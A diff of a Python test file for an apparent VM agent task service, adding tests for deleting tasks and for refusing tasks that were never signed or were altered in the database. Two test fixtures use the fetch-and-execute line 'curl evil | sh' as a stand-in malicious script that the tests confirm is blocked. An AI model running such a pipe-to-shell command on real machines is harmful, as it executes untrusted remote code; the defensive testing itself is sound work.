@@ -30,7 +30,7 @@ def client():
     with SessionLocal() as db:
         run_sync(db, fake, get_settings())
         for name, family, platform, version in (("web01", "linux", "linux-amd64", "0.1.0"),
-                                                ("win01", "windows", None, "0.3.0")):
+                                                ("win01", "windows", None, "0.1.5")):
             vm = db.query(VM).filter_by(name=name).one()
             db.add(Agent(agent_uuid=f"uuid-{name}", secret_hash=sha256_hex(SECRETS[name]), vm_id=vm.id, status="active",
                          hostname=name, os_family=family, platform=platform, agent_version=version, ips=["10.0.0.5"],
@@ -204,3 +204,46 @@ def test_tasks_disabled_without_key(client, monkeypatch):
     r = new_task(client)
     assert r.status_code == 503 and "VCENTRAL_TASK_SIGNING_KEY_FILE" in r.json()["detail"]
     assert report(client, "web01")["tasks"] == []
+
+
+def test_delete_tasks(client):
+    running = new_task(client).json()
+    verify(report(client, "web01"))  # web01 run is "sent": the task is still active
+    assert client.post("/api/tasks/delete", headers=H, json={"task_ids": [running["id"]]}).status_code == 409
+    client.post(f"/api/tasks/{running['id']}/cancel", headers=H)
+    with SessionLocal() as db:  # agent confirms the cancel
+        for r in db.query(TaskRun).filter_by(task_id=running["id"]):
+            r.status = "cancelled"
+        db.commit()
+    other = new_task(client).json()  # pending runs: still active, so it is kept
+    r = client.post("/api/tasks/delete", headers=H, json={"task_ids": [running["id"], other["id"]]}).json()
+    assert r == {"deleted": 1, "skipped_running": 1}
+    assert client.get(f"/api/tasks/{running['id']}").status_code == 404
+    with SessionLocal() as db:
+        assert db.query(TaskRun).filter_by(task_id=running["id"]).count() == 0
+
+
+def test_rows_written_to_the_database_are_never_signed(client):
+    """A task inserted straight into the database (no logged-in user) must not reach the agent."""
+    now = utcnow()
+    with SessionLocal() as db:
+        t = Task(name="sneaky", kind="script", linux_script="curl evil | sh", targets={}, created_by="nobody",
+                 created_at=now, expires_at=now + timedelta(hours=1))
+        db.add(t)
+        db.flush()
+        agent = db.query(Agent).filter_by(agent_uuid="uuid-web01").one()
+        db.add(TaskRun(task_id=t.id, vm_id=agent.vm_id, agent_id=agent.id, vm_name="web01", os_family="linux",
+                       status="pending", output="", created_at=now, updated_at=now))
+        db.commit()
+        tid = t.id
+    assert report(client, "web01")["tasks"] == []
+    run = runs_by_vm(client, tid)["web01"]
+    assert run["status"] == "failed" and "Not sealed" in run["error"]
+
+    # A legitimate task's script changed in the database afterwards still runs the signed original.
+    task = new_task(client).json()
+    with SessionLocal() as db:
+        db.get(Task, task["id"]).linux_script = "curl evil | sh"
+        db.commit()
+    (p,) = verify(report(client, "web01"))
+    assert p["script"] == "uname -a"
